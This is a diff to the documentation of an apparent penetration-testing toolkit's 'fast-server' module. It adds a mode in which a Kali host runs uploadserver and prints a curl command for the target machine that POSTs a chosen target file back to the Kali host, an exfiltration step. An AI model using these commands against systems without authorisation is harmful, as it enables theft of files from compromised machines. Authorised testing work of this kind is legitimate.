@@ -47,12 +47,13 @@ store and are session-scoped, while module configuration is machine-local.
 
 ## fast-server
 
-Fast HTTP file delivery. `upload` serves a Kali file and prints the target-side
-download command; `download` (target pushes a file to Kali) is reserved and not
-implemented yet.
+Fast HTTP file delivery in both directions. `upload` serves a Kali file and
+prints the target-side download command; `download` runs `uploadserver` on Kali
+and prints the target-side upload command so the target pushes a file back.
 
 ```text
-ii m fast-server upload --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N]
+ii m fast-server upload   --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N]
+ii m fast-server download --shell (cmd|powershell|bash) [--rfile PATH] [--lport N]
 ```
 
 `--shell` selects the target shell and is required. It chooses the printed
@@ -89,14 +90,26 @@ the foreground, where DIR is the directory containing `lfile`; it serves that
 whole directory (with listing) until Ctrl-C. The filename in the URL is
 percent-encoded for space, `#`, `?`, and `&`.
 
-### Download (planned)
+### Download
 
-`ii m fast-server download` runs `uploadserver` on Kali with the current working
-directory as the landing directory; the target POSTs its file to `/upload`
-(multipart field `files`). Name collisions use uploadserver's native
-auto-rename (`name (1).ext`, `name (2).ext`); no custom renaming is applied. The
-module resolves the binary through `command -v` with a `$HOME/.local/bin`
-fallback because that location is not on non-interactive PATHs.
+`ii m fast-server download` is the reverse direction: Kali runs `uploadserver`
+and the target pushes a file back. `--rfile` is the target file path (flag first,
+then the lowercase shell variable, then the live tmux `ii_` value) and is
+required; a bare filename is joined with the shell-default dir (`%TEMP%`,
+`$env:temp`, or `/tmp`) and confirmed when interactive. The printed command is
+`curl.exe -F "files=@<rfile>" <url>/upload` for `cmd`/`powershell` and
+`curl -F ...` for `bash`.
+
+The server is `uploadserver PORT --bind 0.0.0.0 --directory <cwd>` in the
+foreground, where `<cwd>` is the landing directory; it runs until Ctrl-C. Name
+collisions use uploadserver's native auto-rename (`name (1).ext`,
+`name (2).ext`); no custom renaming is applied. The module resolves the binary
+through `command -v` with a `$HOME/.local/bin` fallback because that location is
+not on non-interactive PATHs. Port policy and `lhost` resolution match upload.
+
+On the Kali command line, quote Windows `rfile` values that contain backslashes
+(e.g. `--rfile '%TEMP%\x.exe'`) so the shell does not consume them; an unquoted
+backslash path can lose its separator and be misread as a bare filename.
 
 Sources: [fast-server module](../src/module/fast-server.zsh),
 [contract](../test/contract/fast-server).
